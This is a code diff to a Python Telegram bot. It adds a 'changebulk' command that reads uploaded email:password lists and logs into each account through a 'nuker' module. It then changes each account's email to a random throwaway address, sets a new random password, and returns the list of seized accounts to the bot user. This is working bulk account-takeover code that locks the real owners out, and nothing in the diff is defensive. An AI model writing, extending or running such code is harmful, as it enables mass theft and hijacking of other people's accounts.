@@ -1868,6 +1868,29 @@ if bot:
                     if _n.startswith("bulk_") and _n.endswith(".txt"): (_rd/_n).write_text(str(_txt),encoding="utf-8")
             except Exception: pass
             load_admins(); bot.reply_to(message,"✅ Full backup restored"); return
+        if "changebulk" in cap:
+            info=bot.get_file(message.document.file_id); raw=bot.download_file(info.file_path).decode("utf-8","ignore")
+            out=[]; okc=0
+            for line in raw.splitlines():
+                if ":" not in line: continue
+                email,pw=line.strip().split(":",1)
+                try:
+                    lr=nuker.login(email.strip(),pw.strip())
+                    if not lr.get("ok"): out.append(line.strip()+" | FAILED login"); continue
+                    uid2=message.from_user.id
+                    nuker.save_token(uid2,lr["auth"],email.strip(),pw.strip(),lr.get("refresh_token",""),lr.get("firebase_uid",""))
+                    import random,string
+                    ne="cpm1pickle"+"".join(random.choices(string.digits,k=7))+"@gmail.com"
+                    npw="".join(random.choices(string.ascii_letters+string.digits,k=10))
+                    r1=nuker.change_email(uid2,ne)
+                    if not r1.get("ok"): out.append(line.strip()+" | FAILED email"); continue
+                    r2=nuker.change_password(uid2,npw)
+                    if not r2.get("ok"): out.append(ne+":"+pw.strip()+" | FAILED password"); continue
+                    out.append(ne+":"+npw); okc+=1
+                except Exception as e:
+                    out.append(line.strip()+" | FAILED")
+            bio=__import__("io").BytesIO(("\n".join(out)).encode()); bio.name="changed_accounts.txt"
+            bot.send_document(message.chat.id,bio,caption="✅ Changed %d accounts"%okc); return
         if "restoredesigns" not in cap: return
         info=bot.get_file(message.document.file_id); raw=bot.download_file(info.file_path).decode("utf-8","ignore")
         added=0
